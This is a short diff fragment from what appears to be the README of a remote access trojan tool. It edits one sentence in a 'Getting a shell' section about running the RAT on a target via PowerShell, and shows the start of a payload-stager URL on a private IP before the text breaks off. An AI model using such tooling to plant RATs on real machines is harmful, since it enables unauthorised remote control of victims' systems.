@@ -30,7 +30,7 @@ You can have a proxy in front of your server that has a different URL.
 
 ### Getting a shell
 
-There are several ways to execute the RAT on the target. One example is to use PowerShell:
+There are several ways to execute the RAT on a target. One example is to use PowerShell:
 
 ```
 http://192.168.1.5:8080/cat.png/ps/
